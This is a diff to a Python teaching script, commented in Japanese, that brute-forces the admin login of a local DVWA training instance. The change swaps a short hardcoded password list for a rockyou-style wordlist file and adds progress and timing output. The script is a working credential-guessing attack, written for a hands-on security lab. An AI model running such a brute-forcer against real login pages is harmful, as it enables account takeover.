@@ -4,21 +4,36 @@ DVWA Brute Force (Low) の総当たり攻撃デモ。
 標準ライブラリのみで書かれているので、Dockerの公式pythonイメージで
 そのまま実行できます(pip installなど追加のセットアップは不要)。
 
+ワードリストには rockyou.txt (実際の漏洩パスワードから作られた、
+ペネトレーションテストで世界的に使われる定番辞書)風のサンプルを使用します。
+詳しくは wordlists/rockyou-sample.txt のコメントを参照してください。
+
+デフォルトの wordlists/rockyou-sample.txt の代わりに、
+本物のrockyou.txt(やその他の辞書ファイル)を使いたい場合は、
+第1引数にファイルパスを渡してください:
+
+    python brute_force.py /path/to/rockyou.txt
+
 実行方法は handson/README.md を参照してください。
 """
 
 import http.cookiejar
 import re
+import sys
+import time
 import urllib.error
 import urllib.parse
 import urllib.request
+from pathlib import Path
 
 BASE_URL = "http://host.docker.internal:4280"
 TARGET_USER = "admin"
+DEFAULT_WORDLIST_PATH = Path(__file__).parent / "wordlists" / "rockyou-sample.txt"
 
-# 実際にはもっと大きな辞書(rockyou.txt など)を使いますが、
-# デモ用にごく短いリストにしています。
-WORDLIST = ["123456", "letmein", "qwerty", "password", "admin123"]
+
+def load_wordlist(path):
+    lines = Path(path).read_text(encoding="utf-8", errors="ignore").splitlines()
+    return [line for line in lines if line and not line.startswith("#")]
 
 cookie_jar = http.cookiejar.CookieJar()
 opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cookie_jar))
@@ -70,6 +85,10 @@ def try_password(username, password):
 
 
 def main():
+    wordlist_path = sys.argv[1] if len(sys.argv) > 1 else DEFAULT_WORDLIST_PATH
+    wordlist = load_wordlist(wordlist_path)
+    print(f"[*] ワードリスト: {wordlist_path} ({len(wordlist)}件)")
+
     print("[*] admin/password でログインし、セッションを確立します...")
     login("admin", "password")
 
@@ -77,13 +96,16 @@ def main():
     set_security_level_low()
 
     print(f"[*] ユーザー '{TARGET_USER}' のパスワードを総当たりで探索します...")
-    for candidate in WORDLIST:
-        print(f"    試行中: {candidate}")
+    start = time.monotonic()
+    for i, candidate in enumerate(wordlist, start=1):
+        print(f"    [{i}/{len(wordlist)}] 試行中: {candidate}")
         if try_password(TARGET_USER, candidate):
-            print(f"[+] 発見: {candidate}")
+            elapsed = time.monotonic() - start
+            print(f"[+] 発見: {candidate} ({i}回の試行, {elapsed:.1f}秒)")
             break
     else:
-        print("[-] ワードリスト内には見つかりませんでした。")
+        elapsed = time.monotonic() - start
+        print(f"[-] ワードリスト内には見つかりませんでした。({len(wordlist)}回の試行, {elapsed:.1f}秒)")
 
 
 if __name__ == "__main__":
